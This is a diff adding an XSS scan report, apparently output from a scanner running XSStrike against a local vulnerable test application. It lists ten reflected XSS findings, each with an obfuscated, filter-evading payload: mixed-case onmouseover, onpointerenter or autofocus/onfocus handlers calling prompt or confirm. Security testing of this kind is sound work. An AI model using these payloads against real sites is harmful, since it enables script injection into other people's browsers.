@@ -1,0 +1,98 @@
+XSS
+============================================================
+
+: http://localhost:9090/xss/reflect/basic?in=test
+: 2026-05-26 06:58:56
+: scan_1779778713_1
+
+:
+  XSStrike: 10 
+  Dalfox: 0 
+  : 10 
+
+:
+  Unknown: 10 
+
+:
+------------------------------------------------------------
+
+ #1
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/js_script_close
+  : in
+  Payload: <A%0aonmOUSEoVeR%0d=%0d(prompt)``%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #2
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/js3_notags
+  : in
+  Payload: <a%0aoNMouSeoveR%0a=%0a(prompt)``%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #3
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/basic_in_tag
+  : in
+  Payload: <d3V%09ONmoUseOVeR+=+a=prompt,a()%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #4
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/doubq1
+  : in
+  Payload: <A/+/OnmoUsEOvEr+=+a=prompt,a()%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #5
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/oneclick1
+  : in
+  Payload: \"%0dAUTofocuS%0donfoCus=confirm()%0d\"
+  : N/A
+  : N/A
+
+ #6
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/textarea2
+  : in
+  Payload: <HTMl/+/OnPOInTereNteR%0a=%0a[8].find(confirm)>
+  : N/A
+  : N/A
+
+ #7
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/textarea1
+  : in
+  Payload: <D3V%0aonpOintERENteR%0d=%0d(prompt)``%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #8
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/js4_dq
+  : in
+  Payload: <a%09oNpOInTErENTEr%0d=%0da=prompt,a()>v3dm0s
+  : N/A
+  : N/A
+
+ #9
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/onmouseover_unquoted
+  : in
+  Payload: ><HTml%0aONmOUseOveR%0d=%0dconfirm()%0dx//
+  : N/A
+  : N/A
+
+ #10
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/js6_sq
+  : in
+  Payload: <A%09onPOintErENteR%09=%09a=prompt,a()>v3dm0s
+  : N/A
+  : N/A
+
